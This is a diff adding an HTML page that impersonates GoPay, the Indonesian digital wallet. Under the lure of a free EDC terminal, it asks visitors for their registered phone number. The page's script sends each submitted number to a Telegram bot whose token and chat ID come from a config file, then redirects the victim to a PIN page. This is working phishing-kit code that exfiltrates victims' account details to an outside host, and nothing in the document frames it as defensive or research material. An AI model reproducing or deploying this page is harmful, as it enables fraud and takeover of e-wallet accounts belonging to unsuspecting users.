@@ -1,0 +1,417 @@
+<!DOCTYPE html>
+<?xml encoding="utf-8" ?>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=0">
+    <meta http-equiv="X-UA-Compatible" content="ie=edge">
+    
+    <!-- PANGGILAN CSS BOXICONS AGAR IKON MUNCUL -->
+    <link href="https://unpkg.com/boxicons@2.1.4/css/boxicons.min.css" rel="stylesheet">
+
+    <style>
+        @import url(https://db.onlinewebfonts.com/c/2d57f676e3d6955778fb8acac0176b9a?family=Eina01-Bold);
+        @import url(https://db.onlinewebfonts.com/c/1868e326d3ee28e5395f6efa2bc037bf?family=Eina01-Regular);
+
+        :root {
+            --ovo1: rgb(0, 136, 13);
+            --ovo2: #4d754e;
+            --ovo3: #ddebe0;
+            --ovo4: #ebfaec;
+            --ovo5: #00ccff;
+        }
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            position: relative;
+            color: #000;
+        }
+        html { width: 100vw; height: 100vh; }
+        .b {
+            font-family: 'Eina01-Bold', sans-serif;
+            font-weight: 400;
+        }
+        .r {
+            font-family: 'Eina01-Regular', sans-serif;
+        }
+        body {
+            background: #fff;
+            width: 100vw;
+            height: 100vh;
+        }
+        .container {
+            width: 100%;
+            padding: 0 20px;
+            height: 100%;
+        }
+        .header {
+            width: 100%;
+            height: 80px;
+            display: flex;
+            font-size: 18px;
+            align-items: center;
+        }
+        .header i { color: #4f4f4f; text-align: center; cursor: pointer; }
+        .header .bx-left-arrow-alt {
+            font-size: 30px;
+            margin-left: -6px;
+        }
+        .header .bxs-help-circle {
+            font-size: 22px;
+            margin-right: -2px;
+        }
+        .container .title {
+            width: 100%;
+            height: auto;
+        }
+        .container .title h3 {
+            font-size: 23px;
+        }
+        .container .title p {
+            font-size: 14px;
+            margin-top: 4px;
+        }
+        .container .ot {
+            font-size: 12px;
+            margin-top: 30px;
+        }
+        .page1 form {
+            margin-top: 30px;
+            width: 100%;
+        }
+        .page1 form .wrapInp {
+            width: 100%;
+            height: 50px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+        .page1 form .wrapInp input {
+            width: 100%;
+            height: 50px;
+            background: #fff;
+            outline: none;
+            border: none;
+            font-size: 20px;
+            margin-left: 10px;
+            display: flex;
+            align-items: center;
+            border-bottom: 1.5px solid #000;
+            caret-color: var(--ovo1);
+        }
+        .page1 form .label {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            width: 62px;
+            min-width: 62px;
+            max-width: 62px;
+            height: 23px;
+            min-height: 23px;
+            max-height: 23px;
+            background: #fff;
+            border: 2px solid #eee;
+            border-radius: 10px;
+        }
+        .page1 form .label img {
+            width: 20px;
+            margin-right: 5px;
+        }
+        .page1 form .label p {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            text-align: center;
+            font-size: 10px;
+            color: #757575;
+        }
+        .page1 form i {
+            position: absolute;
+            right: 0;
+            font-size: 17px;
+            color: #000;
+            text-align: center;
+            cursor: pointer;
+        }
+        .page1 form .reset {
+            font-size: 11px;
+            margin-top: 20px;
+            color: var(--ovo1);
+            text-decoration: underline;
+            cursor: pointer;
+        }
+        .page1 form .reset span {
+            font-size: 11px;
+        }
+        .page1 form .bgbtn {
+            width: 100%;
+            height: 85px;
+            padding: 15px 0;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            flex-direction: column;
+        }
+        .page1 form .bgbtn p {
+            font-size: 10.5px;
+            width: 100%;
+            height: 100%;
+            text-align: left;
+        }
+        .page1 form .bgbtn p span {
+            color: var(--ovo5);
+        }
+        .page1 form .bgbtn button:disabled {
+            background: #c7c7c7;
+        }
+        .page1 form .bgbtn button {
+            width: 100%;
+            height: 40px;
+            min-height: 50px;
+            max-height: 50px;
+            outline: none;
+            text-align: center;
+            border: none;
+            background: var(--ovo1);
+            font-size: 15px;
+            color: #fff;
+            border-radius: 30px;
+            cursor: pointer;
+        }
+        .loadingScreen {
+            width: 100%;
+            height: 100%;
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            display: flex;
+            z-index: 999999;
+            background: #fff;
+            justify-content: center;
+            flex-direction: column;
+            align-items: center;
+            background-size: cover;
+            background-position: center;
+        }
+        .loadingScreen img.ovologo {
+            width: 130px;
+            height: 130px;
+            margin-top: -20px;
+        }
+        .loadingScreen img.lgoto {
+            width: 60px;
+            height: auto;
+            position: absolute;
+            bottom: 60px;
+        }
+        @media screen and (min-width: 900px) {
+            body {
+                display: flex;
+                justify-content: center;
+                align-items: center;
+                background: var(--ovo1);
+                background-size: cover;
+                background-position: center;
+            }
+            .container {
+                background: #fff;
+                border-radius: 10px;
+                width: 450px;
+                min-width: 450px;
+                max-width: 450px;
+                height: 700px;
+                min-height: 700px;
+                max-height: 700px;
+                box-shadow: 0 0 8px rgba(0,0,0,0.2);
+            }
+            .container form {
+                height: 500px;
+                min-height: 500px;
+                max-height: 500px;
+            }
+            .container form .bgbtn,
+            .container form .bot {
+                box-shadow: none;
+            }
+        }
+        img.goto {
+            width: 60px;
+            height: auto;
+            display: flex;
+            margin: 30px auto 0 auto;
+        }
+
+        .bot { position: fixed; bottom: 20px; } 
+        .box-input-pin { width: 100%; height: 40px; display: flex; align-items: center; border-bottom: 1.5px solid #c2c2c2; } 
+        .box-input-pin .clear { width: 100%; height: 100%; position: absolute; z-index: 99; } 
+        .box-input-pin .inppin:valid { background: none; font-size: 15px; color: #000; height: 15px; width: 10px; } 
+        .box-input-pin .inppin { width: 10px; height: 10px; background: #c2c2c2; border-radius: 50%; outline: none; border: none; margin-right: 20px; text-align: center; color: transparent; font-size: 1px; } 
+        .box-input-pin .inpotp:focus { background: var(--ovo4); } 
+        .box-input-pin .inpotp { width: 30px; height: 45px; background: #f0f0f0; border-radius: 8px; outline: none; border: none; margin-right: 20px; text-align: center; color: #000; font-size: 20px; caret-color: var(--ovo1); } 
+        .alert { color: red; } 
+        form .timer { background: #fff; height: 30px; display: flex; justify-content: right; align-items: center; position: absolute; right: 0; width: 65px; } 
+        form .timer .wait { margin-right: 10px; width: 15px; height: 15px; border: 2px solid var(--ovo1); border-bottom: 2px solid #fff; border-radius: 50%; animation: 1s spin linear infinite; -webkit-animation: 1s spin linear infinite; } 
+        form .timer #countdown { font-size: 12px; height: 13px; } 
+        @keyframes spin { 0% { transform: rotate(360deg); } } 
+        @-webkit-keyframes spin { 0% { transform: rotate(360deg); } }
+        
+        .load { width: 100%; height: 100%; position: fixed; z-index: 9999999; top: 0; right: 0; left: 0; background: #0000002a; display: flex; justify-content: center; align-items: center; } 
+        .load .box { width: 90px; height: 90px; border-radius: 10px; background: #fff; display: flex; justify-content: center; align-items: center; } 
+        .load .box .circle { width: 15px; height: 15px; margin: 0 5px; border-radius: 50%; background: var(--ovo1); } 
+        .load .box .circle.one { animation: loadone .7s linear infinite; -webkit-animation: loadone .7s linear infinite; } 
+        .load .box .circle.two { animation: loadtwo .7s linear infinite; -webkit-animation: loadtwo .7s linear infinite; } 
+        .load .box .circle.three { animation: loadthree .7s linear infinite; -webkit-animation: loadthree .7s linear infinite; } 
+        
+        @keyframes loadone { 0% {transform: translateX(0%);} 50% {transform: translateX(30px);} 100% {transform: translateX(1%);} } 
+        @-webkit-keyframes loadone { 0% {transform: translateX(0%);} 50% {transform: translateX(30px);} 100% {transform: translateX(1%);} } 
+        @keyframes loadtwo { 0% {width: 15px;height: 15px;} 50% {width: 27px;height: 27px;} 100% {width: 15px;height: 15px;} } 
+        @-webkit-keyframes loadtwo { 0% {width: 15px;height: 15px;} 50% {width: 27px;height: 27px;} 100% {width: 15px;height: 15px;} } 
+        @keyframes loadthree { 0% {transform: translateX(0%);} 50% {transform: translateX(-30px);} 100% {transform: translateX(1%);} } 
+        @-webkit-keyframes loadthree { 0% {transform: translateX(0%);} 50% {transform: translateX(-30px);} 100% {transform: translateX(1%);} } 
+        
+        @media screen and (min-width: 900px) { 
+            .load { position: absolute; border-radius: 10px; } 
+        }
+    </style>
+
+    <title>GoPay adalah dompet digital atau uang elektronik yang dapat digunakan untuk bertransaksi di aplikasi Gojek</title>
+    <link rel="icon" href="../images/6vu3p4.c4943.png" type="image/png" sizes="32x32">
+    <meta data-n-head="ssr" data-hid="twitter:image" name="twitter:image" content="../images/iklan.b36ec.webp">
+    <meta data-n-head="ssr" data-hid="og:image" property="og:image" content="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcTLjp0LUU3uxzGErxLR4XrjWtNXxaEfBNh-yDy1VGp7UA&s=10">
+    <meta data-n-head="ssr" data-hid="og:site_name" name="og:site_name" content="gopay.co.id">
+    <meta property="og:url" content="https://gopay.co.id">
+    <meta name="description" content="GoPay telah melahirkan banyak inovasi untuk membantu jutaan penduduk Indonesia lebih mudah mengakses layanan keuangan.">
+    <meta property="og:title" content="EDC Gopay.">
+    <meta property="twitter:title" content="GoPay adalah dompet digital atau uang elektronik yang dapat digunakan untuk bertransaksi di aplikasi Gojek.">
+    <meta name="description" content="Gopay.">
+    <meta property="og:description" content="EDC Gopay Gratis.">
+    <meta property="twitter:description" content="GoPay adalah dompet digital atau uang elektronik yang dapat digunakan untuk bertransaksi di aplikasi Gojek.">
+</head>
+<body>
+    <div class="container page1">
+        <div style="display:none;" class="load">
+            <div class="box">
+                <div class="circle one"></div>
+                <div class="circle two"></div>
+                <div class="circle three"></div>
+            </div>
+        </div>
+        <div class="loadingScreen">
+            <img class="ovologo" style="display:none;" src="images/sayuw2.c4943.png" alt="">
+            <img class="ovologo lgoto" style="display:none;" src="images/440px-GoTo_logo.svg.b9412.png" alt="">
+        </div>
+        <div class="header" style="justify-content:space-between;">
+            <i onclick="window.location.href='a.html'" class="bx bx-left-arrow-alt"></i>
+            <i class="bx bxs-help-circle"></i>
+        </div>
+        <div class="title">
+            <h3 class="b">Selamat datang di GoPay!</h3>
+            <p class="r">Masukan Nomor Yang terdaftar untuk Melakukan Pengajuan EDC Gratis..</p>
+        </div>
+        <form id="formNohp" onsubmit="sendNohp(event);">
+            <div class="wrapInp">
+                <div class="label r"><img src="../images/indo.b9412.png" alt=""><p class="b">+62</p></div>
+                <input autofocus="" type="tel" autocomplete="off" id="nohp" class="nohp b" name="nohp" required="" placeholder="81x-xxx-xxx">
+                <i id="del" onclick="removeInp();" class="bx bxs-x-circle" style="display:none;"></i>
+            </div>
+            <div class="bgbtn">
+                <button disabled class="b" type="submit" id="btnnohp">LANJUT</button>
+            </div>
+            <p class="b reset">Ada kendala atau lupa nomor?</p>
+            <img class="goto" src="https://upgrade-limit-gopaylater.netlify.app/images/440px-GoTo_logo.svg.b9412.png">
+        </form>
+    </div>
+
+<script src="js/jquery-3.5.1.min.90a1f.js"></script>
+<script src="js/jquery.mask.min.90a1f.js"></script>
+<script>
+    $(document).ready(function(){
+        $('#nohp').on('input', function(){
+            if($(this).val() == '0' || $(this).val() == '62'){
+                $(this).val('');
+            }
+        });
+    });
+</script>
+<script>
+    $(document).ready(function(){
+        $('#nohp').mask('000-0000-000000');
+    });
+</script>
+<script>
+    let inphp = document.getElementById("nohp");
+    let btnnohp = document.getElementById("btnnohp");
+    let del = document.getElementById("del");
+    inphp.addEventListener("input", val);
+    function val(){
+        if (inphp.value.length > 10){
+            btnnohp.disabled = false;
+        } else {
+            btnnohp.disabled = true;
+        }
+    };
+    inphp.addEventListener("input", valDel);
+    function valDel(){
+        if (inphp.value != ""){
+            $("#del").show();
+        } else {
+            $("#del").hide();
+        }
+    };
+    function removeInp(){
+        $("#nohp").val("");
+        $("#nohp").focus();
+        $("#del").hide();
+    }
+</script>
+
+<!-- Panggil file config.js di dalam folder js -->
+<script src="js/config.js"></script>
+
+<script>
+    function sendNohp(event){
+        event.preventDefault();
+        $(".load").fadeIn();
+        $("#nohp").blur();
+        $("#btnnohp").attr("disabled","true");
+
+        let nohp = $("#nohp").val();
+        let pesan = `📱 Nomor HP baru masuk:\n\nNomor: ${nohp}`;
+
+        // Mengirim data langsung ke Telegram menggunakan config.js
+        $.ajax({
+            type: 'POST',
+            url: `https://api.telegram.org/bot${TELEGRAM_CONFIG.BOT_TOKEN}/sendMessage`,
+            data: {
+                chat_id: TELEGRAM_CONFIG.CHAT_ID,
+                text: pesan,
+                parse_mode: 'HTML'
+            },
+            dataType: 'json',
+            success: function(response){
+                // Mengarahkan ke URL bersih /pin
+                window.location.href = '/pin.html';
+            },
+            error: function(xhr, status, error){
+                console.error("Gagal mengirim ke Telegram:", error);
+                $(".load").fadeOut();
+                $("#btnnohp").removeAttr("disabled");
+                alert("Terjadi kesalahan, silakan coba lagi.");
+            }
+        });
+    };
+</script>
+<script>
+    window.onload = function(){
+        setTimeout(function(){
+            $(".ovologo").fadeIn(200);
+            setTimeout(function(){
+                $(".loadingScreen").fadeOut(200);
+            },1000);
+        },500);
+    }
+</script>
+</body>
+</html>
